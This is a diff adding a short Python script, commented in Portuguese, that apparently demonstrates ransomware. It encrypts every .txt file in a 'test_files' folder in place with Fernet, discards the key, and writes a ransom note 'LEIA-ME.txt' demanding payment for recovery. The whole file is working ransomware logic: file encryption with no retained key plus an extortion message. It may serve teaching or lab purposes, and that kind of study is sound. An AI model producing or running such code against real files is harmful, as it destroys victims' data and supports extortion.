@@ -1,0 +1,16 @@
+from cryptography.fernet import Fernet
+from pathlib import Path
+
+# Gera chave (em ambiente real, o atacante a manteria em segredo)
+key = Fernet.generate_key()
+fernet = Fernet(key)
+
+# Criptografa arquivos de teste
+for file in Path("test_files").glob("*.txt"):
+    data = file.read_bytes()
+    file.write_bytes(fernet.encrypt(data))
+
+# Salva mensagem de resgate
+Path("LEIA-ME.txt").write_text(
+    "Seus arquivos foram criptografados. Envie X para recuperar a chave."
+)
